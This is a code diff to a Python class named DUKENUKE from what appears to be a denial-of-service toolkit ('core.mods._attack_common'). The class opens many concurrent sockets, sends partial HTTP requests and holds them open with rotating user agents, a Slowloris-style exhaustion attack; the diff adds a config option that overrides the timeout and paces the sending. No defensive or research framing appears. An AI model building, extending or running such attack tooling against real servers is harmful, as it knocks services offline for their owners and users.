@@ -17,10 +17,13 @@ from core.mods._attack_common import (
 )
 
 class DUKENUKE(object):
-    def __init__(self, concurrency=32, timeout=10.0, hold_seconds=30.0, connections_per_worker=4, allow_private=False):
+    def __init__(self, concurrency=32, timeout=10.0, hold_seconds=30.0, connections_per_worker=4, allow_private=False, config=None):
+        self.config = config
         self.connections_per_worker = bounded_int(connections_per_worker, "connections per worker", 1, 64)
         self.concurrency = effective_concurrency(bounded_int(concurrency, "concurrency", 1, MAX_CONCURRENCY), per_worker=self.connections_per_worker)
         self.timeout = bounded_float(timeout, "timeout", 0.1, 60.0)
+        if config is not None and config.timeout:
+            self.timeout = bounded_float(config.timeout, "timeout", 0.1, 60.0)
         self.hold_seconds = bounded_float(hold_seconds, "hold seconds", 0.1, 300.0)
         self.allow_private = bool(allow_private)
         self.user_agents = load_user_agents()
@@ -45,6 +48,8 @@ class DUKENUKE(object):
                         stats.increment("connections")
                         try:
                             sock.sendall(self._partial_request(host))
+                            if self.config is not None:
+                                self.config.pace()
                             stats.increment("requests")
                         except OSError:
                             stats.increment("errors")
